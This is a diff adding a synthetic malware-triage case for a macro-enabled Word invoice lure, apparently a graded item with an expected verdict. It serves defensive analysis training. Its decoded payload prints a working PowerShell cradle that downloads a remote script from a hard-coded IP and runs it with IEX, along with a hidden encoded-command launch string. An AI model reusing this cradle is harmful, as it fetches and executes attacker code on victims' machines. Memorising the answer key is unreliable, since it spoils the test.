@@ -1,0 +1,31 @@
+Case ID: case-003
+Artifact type: file_sample
+Source: synthetic PE analysis
+
+==== file metadata ====
+filename:  invoice_q2_2026.docm
+sha256:    9f6a2c5d3b1e2f48d77c1abc9f8e2d7541b0a4e9c2d6f7a9b3c8d5e4f1a2b3c4
+sha1:      4e7b3a1d8f2c0e9b7a6d5c4b3a2e1d0f9e8d7c6b
+md5:       a1b2c3d4e5f60718293a4b5c6d7e8f90
+size:      88_320 bytes
+type:      Microsoft Office Word document (Open XML, macro-enabled)
+
+==== oletools / olevba excerpts ====
+Macro stream:        VBA/ThisDocument
+AutoExec keywords:   AutoOpen, Document_Open
+Shell keywords:      Shell, CreateObject("Wscript.Shell")
+Suspicious strings:  "powershell -nop -w hidden -enc"
+Base64 blobs:        2 found, 614 bytes total
+
+==== decoded payload ====
+$wc = New-Object Net.WebClient
+$wc.Headers.Add('User-Agent','Mozilla/5.0 (Windows NT 10.0)')
+IEX $wc.DownloadString('http://185.234.72.18/payload.ps1')
+
+==== indicators ====
+- macro auto-executes on open
+- spawns powershell with hidden window + encoded command
+- IEX (Invoke-Expression) of remote payload (T1059.001 + T1105)
+- C2 host overlaps with case-002 beacon destination
+
+Expected verdict: Macro-based Phishing Doc / dropper (T1566.001, T1204.002, T1059.001)
